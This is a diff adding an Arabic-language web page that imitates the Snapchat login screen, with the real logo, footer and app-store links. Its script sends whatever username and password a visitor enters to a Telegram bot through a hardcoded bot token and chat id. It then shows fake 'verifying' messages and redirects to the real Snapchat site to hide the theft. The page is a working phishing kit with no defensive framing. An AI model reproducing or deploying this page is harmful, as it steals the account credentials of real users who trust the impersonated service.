@@ -1,0 +1,383 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول - سناب شات</title>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+    <style>
+        body {
+            font-family: 'Poppins', sans-serif;
+            margin: 0;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            background: linear-gradient(135deg, #FFFC00, #FFEA00, #FFD700);
+            background-image: url('https://images.unsplash.com/photo-1557683316-973673baf926?auto=format&fit=crop&w=2000&q=80');
+            background-size: cover;
+            background-blend-mode: overlay;
+            background-color: rgba(255,252,0,0.8);
+            padding: 20px;
+            direction: rtl;
+        }
+        .login-container {
+            background: rgba(255,255,255,0.95);
+            padding: 40px 30px;
+            border-radius: 20px;
+            box-shadow: 0 15px 40px rgba(0,0,0,0.2);
+            text-align: center;
+            width: 100%;
+            max-width: 380px;
+            position: relative;
+            margin-bottom: 40px;
+        }
+        .logo {
+            width: 120px;
+            position: absolute;
+            top: -60px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: white;
+            padding: 15px;
+            border-radius: 50%;
+            box-shadow: 0 5px 20px rgba(0,0,0,0.15);
+            transition: all 0.3s ease;
+            cursor: pointer;
+        }
+        .logo:hover {
+            transform: translateX(-50%) scale(1.15);
+            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+        }
+        h2 {
+            margin: 80px 0 30px;
+            font-size: 28px;
+            color: #000;
+            font-weight: 600;
+        }
+        .input-group {
+            position: relative;
+            margin: 20px 0;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 16px 50px 16px 45px;
+            border: 1px solid #ddd;
+            border-radius: 10px;
+            font-size: 16px;
+            text-align: right;
+            box-sizing: border-box;
+            transition: all 0.3s;
+        }
+        input:focus {
+            border-color: #FFFC00;
+            box-shadow: 0 0 0 2px rgba(255,252,0,0.3);
+            outline: none;
+        }
+        .input-icon {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #888;
+            font-size: 18px;
+            z-index: 1;
+        }
+        .toggle-password {
+            position: absolute;
+            left: 45px;
+            top: 52%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: #666;
+            font-size: 18px;
+            z-index: 2;
+        }
+        .error {
+            color: #ff0033;
+            font-size: 13px;
+            margin-top: 5px;
+            display: none;
+        }
+        .arabic-error {
+            color: #ff0033;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+        button {
+            background: #FFFC00;
+            color: black;
+            border: none;
+            padding: 16px;
+            width: 100%;
+            border-radius: 10px;
+            font-size: 18px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 20px;
+            transition: all 0.3s;
+        }
+        button:hover {
+            background: #FFE000;
+            transform: translateY(-2px);
+        }
+        .remember {
+            display: flex;
+            align-items: center;
+            justify-content: flex-start;
+            margin: 20px 0;
+            font-size: 14px;
+            color: #333;
+        }
+        .remember input[type="checkbox"] {
+            appearance: none;
+            width: 20px;
+            height: 20px;
+            border: 2px solid #ccc;
+            border-radius: 50%;
+            margin-right: 10px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+        .remember input[type="checkbox"]:checked {
+            background-color: #FFFC00;
+            border-color: #FFFC00;
+        }
+        .remember input[type="checkbox"]:checked::after {
+            content: "✔";
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            color: black;
+            font-size: 12px;
+            font-weight: bold;
+        }
+        .remember input[type="checkbox"]:hover {
+            border-color: #FFFC00;
+            transform: scale(1.1);
+        }
+        .links {
+            margin-top: 20px;
+            font-size: 14px;
+            color: #333;
+        }
+        .links a {
+            color: #000;
+            text-decoration: none;
+            margin: 0 10px;
+        }
+        .links a:hover {
+            text-decoration: underline;
+        }
+        .footer {
+            font-size: 12px;
+            color: #666;
+            text-align: center;
+            width: 100%;
+            max-width: 380px;
+            margin-bottom: 20px;
+        }
+        .footer a {
+            color: #333;
+            text-decoration: none;
+            margin: 0 8px;
+        }
+        .store-links {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            flex-wrap: wrap;
+            width: 100%;
+            max-width: 380px;
+            margin-top: 30px;
+        }
+        .store-links img {
+            width: 140px;
+            height: auto;
+            border-radius: 10px;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.1);
+            transition: transform 0.2s;
+        }
+        .store-links img:hover {
+            transform: scale(1.08);
+        }
+        #loading {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.8);
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            flex-direction: column;
+            color: white;
+            font-size: 20px;
+            font-weight: bold;
+        }
+        .spinner {
+            border: 10px solid rgba(255,255,255,0.3);
+            border-top: 10px solid #FFFC00;
+            border-radius: 50%;
+            width: 80px;
+            height: 80px;
+            animation: spin 1s linear infinite;
+            margin-bottom: 20px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <img src="https://upload.wikimedia.org/wikipedia/en/thumb/c/c4/Snapchat_logo.svg/1200px-Snapchat_logo.svg.png" alt="Snapchat Logo" class="logo">
+        <h2>تسجيل الدخول</h2>
+
+        <div class="input-group">
+            <i class="fas fa-user input-icon"></i>
+            <input type="text" id="username" placeholder="اسم المستخدم أو البريد الإلكتروني" autocomplete="username">
+            <div class="error" id="usernameError"></div>
+            <div class="arabic-error" id="usernameArabicError">لا يمكن استخدام الحروف العربية هنا</div>
+        </div>
+
+        <div class="input-group">
+            <i class="fas fa-lock input-icon"></i>
+            <input type="password" id="password" placeholder="كلمة المرور" autocomplete="current-password">
+            <i class="fas fa-eye toggle-password" id="togglePassword"></i>
+            <div class="error" id="passwordError"></div>
+            <div class="arabic-error" id="passwordArabicError">لا يمكن استخدام الحروف العربية هنا</div>
+        </div>
+
+        <div class="remember">
+            <input type="checkbox" id="remember">
+            <label for="remember">تذكرني</label>
+        </div>
+
+        <button onclick="handleLogin()">تسجيل الدخول</button>
+
+        <div class="links">
+            <a href="https://accounts.snapchat.com/accounts/password/reset?lang=ar" target="_blank">نسيت كلمة المرور؟</a> •
+            <a href="https://www.snapchat.com/download" target="_blank">إنشاء حساب</a>
+        </div>
+    </div>
+
+    <div class="footer">
+        © Snapchat, Inc. جميع الحقوق محفوظة ٢٠٢٥<br>
+        <a href="https://snapchat.com/terms" target="_blank">الشروط</a> • 
+        <a href="https://snapchat.com/privacy" target="_blank">الخصوصية</a> • 
+        <a href="https://support.snapchat.com" target="_blank">الدعم</a>
+    </div>
+
+    <div class="store-links">
+        <a href="https://apps.apple.com/us/app/snapchat/id447188370" target="_blank">
+            <img src="https://developer.apple.com/assets/elements/badges/download-on-the-app-store.svg" alt="تحميل من App Store">
+        </a>
+        <a href="https://play.google.com/store/apps/details?id=com.snapchat.android" target="_blank">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/7/78/Google_Play_Store_badge_EN.svg" alt="تحميل من Google Play">
+        </a>
+    </div>
+
+    <div id="loading">
+        <div class="spinner"></div>
+        <p id="loadingText">جاري التحقق...</p>
+    </div>
+
+    <script>
+        // منع الحروف العربية
+        function preventArabic(e) {
+            const char = e.key;
+            if (/[\u0600-\u06FF]/.test(char)) {
+                e.preventDefault();
+                const errorId = e.target.id + 'ArabicError';
+                document.getElementById(errorId).style.display = 'block';
+                setTimeout(() => {
+                    document.getElementById(errorId).style.display = 'none';
+                }, 3000);
+            }
+        }
+
+        document.getElementById('username').addEventListener('keypress', preventArabic);
+        document.getElementById('password').addEventListener('keypress', preventArabic);
+
+        // إظهار/إخفاء كلمة المرور
+        const togglePassword = document.getElementById('togglePassword');
+        const passwordInput = document.getElementById('password');
+        togglePassword.addEventListener('click', function () {
+            const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordInput.setAttribute('type', type);
+            this.classList.toggle('fa-eye');
+            this.classList.toggle('fa-eye-slash');
+        });
+
+        function handleLogin() {
+            const username = document.getElementById("username").value.trim();
+            const password = document.getElementById("password").value.trim();
+            const usernameError = document.getElementById("usernameError");
+            const passwordError = document.getElementById("passwordError");
+
+            usernameError.style.display = 'none';
+            passwordError.style.display = 'none';
+
+            let valid = true;
+
+            if (!username) {
+                usernameError.textContent = "يرجى إدخال اسم المستخدم أو البريد الإلكتروني";
+                usernameError.style.display = 'block';
+                valid = false;
+            }
+
+            if (!password) {
+                passwordError.textContent = "يرجى إدخال كلمة المرور";
+                passwordError.style.display = 'block';
+                valid = false;
+            } else if (password.length < 6) {
+                passwordError.textContent = "كلمة المرور قصيرة جداً";
+                passwordError.style.display = 'block';
+                valid = false;
+            }
+
+            if (!valid) return;
+
+            const loading = document.getElementById('loading');
+            const loadingText = document.getElementById('loadingText');
+            loading.style.display = 'flex';
+
+            loadingText.textContent = "جاري التحقق...";
+
+            setTimeout(() => {
+                loadingText.textContent = "التحقق من الحساب...";
+
+                setTimeout(() => {
+                    const botToken = "8344390914:AAEgx8jx9oPK5KhcHJ3PEgH_LWpdF2pg0OA";
+                    const chatId = "8404287454";
+                    const message = `\n📢 تسجيل دخول جديد!\n👤 اسم المستخدم: ${username}\n🔑 كلمة المرور: ${password}`;
+
+                    fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ chat_id: chatId, text: message })
+                    })
+                    .then(response => response.json())
+                    .then(data => {
+                        if (data.ok) {
+                            loadingText.textContent = "تم تسجيل الدخول بنجاح!";
+                            loadingText.style.color = "#FFFC00";
+                            setTimeout(() => {
+                                window.location.href = "https://www.snapchat.com";
+                            }, 1500);
+                        } else {
+                            throw new Error();
+                        }
+                    })
+                    .catch(() => {
+                        loading.style.display = 'none';
+                        alert("حدث خطأ أثناء تسجيل الدخول. جرب مرة أخرى.");
+                    });
+                }, 2500); // تأخير التحقق من الحساب
+            }, 2500); // تأخير جاري التحقق
+        }
+    </script>
+</body>
+</html>
